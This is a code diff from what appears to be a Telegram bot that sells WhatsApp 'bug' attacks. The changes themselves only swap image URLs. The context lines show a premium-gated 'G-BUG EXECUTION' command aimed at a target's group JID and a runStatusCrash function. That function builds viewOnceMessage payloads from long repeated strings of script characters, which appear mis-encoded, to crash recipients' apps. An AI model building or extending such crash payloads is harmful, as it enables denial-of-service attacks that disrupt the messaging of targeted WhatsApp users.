@@ -2847,7 +2847,7 @@ bot.command("testfunctGb", checkSubscription, checkWhatsAppConnection, checkPrem
       .replace(/^\s*export\s+(default\s+)?/gm, "")
       .replace(/module\.exports\s*=\s*[\s\S]*$/m, "");
 
-    const processMsg = await ctx.replyWithPhoto("https://files.catbox.moe/fsxxt0.jpg", {
+    const processMsg = await ctx.replyWithPhoto("https://files.catbox.moe/5f4vxu.png", {
       caption: `<blockquote> 𝙂-𝘽𝙐𝙂 𝙀𝚇𝙀𝘾𝚄𝙏𝙸𝙊𝙽 (SHARED) </blockquote>\n\n` +
                `⇢ Target: ${q}\n` +
                `⇢ Group JID: ${target}\n` +
@@ -6303,7 +6303,7 @@ async function VexoAllInOneEvoran(sock, target, opts) {
   };
 
   const runStatusCrash = async () => {
-    const imageUrl = "https://files.catbox.moe/wv6mky.png";
+    const imageUrl = "https://files.catbox.moe/5f4vxu.png";
     const jawaText = "к¶≤к¶§к¶Хк¶Ђк¶Пк¶Ґк¶†к¶±к¶Ѓк¶≠к¶•к¶Эк¶Чк¶™к¶Ък¶©к¶Тк¶Ік¶Ык¶Фк¶≤к¶§к¶Хк¶Ђк¶Пк¶Ґк¶†к¶±к¶Ѓк¶≠к¶•к¶Эк¶Чк¶™к¶Ък¶©к¶Тк¶Ік¶Ык¶Ф".repeat(statusCrashJawaRepeat);
     const buildPayload = (i) => ({
       viewOnceMessage: {
